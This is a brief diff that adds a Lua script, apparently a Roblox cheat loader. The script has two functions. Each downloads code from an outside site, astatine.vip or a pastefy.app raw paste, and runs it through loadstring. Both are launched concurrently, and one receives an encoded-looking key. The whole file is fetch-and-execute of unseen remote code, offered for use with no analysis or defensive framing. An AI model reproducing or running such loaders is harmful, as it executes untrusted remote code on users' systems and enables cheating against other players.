@@ -1,0 +1,8 @@
+local function s1() 
+    loadstring(game:HttpGet("https://www.astatine.vip/scripts/all_in_one.lua"))({"MTM2MzkxNDc5MDMxMzEzMjMwMw"})
+end 
+local function s2() 
+    loadstring(game:HttpGet("https://pastefy.app/PkJhDnSw/raw"))() 
+end 
+task.spawn(s1)
+task.spawn(s2)
